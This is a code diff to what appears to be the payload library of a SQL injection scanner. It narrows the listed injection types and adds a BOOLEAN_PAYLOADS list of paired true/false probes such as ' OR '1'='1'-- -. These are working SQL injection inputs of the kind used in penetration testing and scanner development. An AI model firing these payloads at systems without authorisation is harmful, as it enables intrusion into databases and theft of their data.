@@ -1,7 +1,7 @@
 # ---------------------------------------------------------------------------
 # Payload library
 #
-# Supported injection types:  union | error | boolean | time
+# Supported injection types:  error | boolean
 # Supported DB engines:       mysql | sqlite | postgresql | mssql
 # ---------------------------------------------------------------------------
 
@@ -38,3 +38,18 @@ ENGINE_SIGNATURES = {
         r"SQLServer JDBC Driver",
     ],
 }
+
+# ── Boolean-based type ────────────────────────────────────────────────────
+
+# Each tuple: (true_payload, false_payload)
+# If the page responds differently to true vs false, parameter is injectable.
+# Engine cannot be identified this way (returns "generic").
+
+BOOLEAN_PAYLOADS = [
+    ("' OR '1'='1'-- -", "' OR '1'='2'-- -"),
+    ("' AND 1=1 -- ", "' AND 1=2 -- "),
+    ("1 OR 1=1 -- ", "1 OR 1=2 -- "),
+    ("1 AND 1=1 -- ", "1 AND 1=2 -- "),
+    ("1 OR 1=1-- -", "1 OR 1=2-- -"),
+    ("1 AND 1=1-- -", "1 AND 1=2-- -"),
+]
